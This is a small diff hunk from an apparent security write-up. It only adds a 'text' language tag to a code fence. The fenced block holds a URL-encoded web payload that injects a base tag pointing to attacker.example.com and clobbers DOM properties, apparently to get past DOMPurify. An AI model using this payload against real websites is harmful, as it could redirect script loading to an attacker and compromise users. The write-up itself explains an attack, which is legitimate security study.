@@ -134,7 +134,7 @@ DOMPurify before `<base>` stripped.
 
 URL-encoded:
 
-```
+```text
 ?memo=%3Cdiv%20id%3DisDevelopment%3E%3Cbase%20href%3D%22https%3A%2F%2Fattacker.example.com%22%3E%20%3Cform%3E%3Cinput%20name%3Dremove%3E%3Cinput%20name%3DremoveChild%3E%3Cinput%20name%3DparentNode%3E
 ```
 
